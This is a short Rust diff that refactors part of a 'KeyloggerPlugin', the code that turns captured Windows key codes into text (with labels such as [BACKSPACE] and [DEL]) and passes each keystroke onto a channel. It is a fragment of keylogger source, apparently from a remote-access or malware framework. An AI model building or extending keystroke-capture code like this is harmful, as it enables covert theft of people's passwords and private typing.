@@ -258,14 +258,12 @@ impl KeyloggerPlugin {
                 hkl,
             );
 
-            let mut out = String::new();
-
-            if res > 0 {
+            let out = if res > 0 {
                 let chars = std::slice::from_raw_parts(char_buffer.as_ptr(), res as usize);
-                out = String::from_utf16_lossy(chars);
+                String::from_utf16_lossy(chars)
             } else {
                 // Handle special keys manually if ToUnicodeEx fails or for non-printable keys
-                out = match vk_code {
+                match vk_code {
                     0x08 => "[BACKSPACE]".to_string(),
                     0x09 => "[TAB]".to_string(),
                     0x0D => "\n".to_string(),
@@ -273,8 +271,8 @@ impl KeyloggerPlugin {
                     0x20 => " ".to_string(),
                     0x2E => "[DEL]".to_string(),
                     _ => "".to_string(),
-                };
-            }
+                }
+            };
 
             if !out.is_empty() {
                 let _ = KEY_CHANNEL.0.send(out);
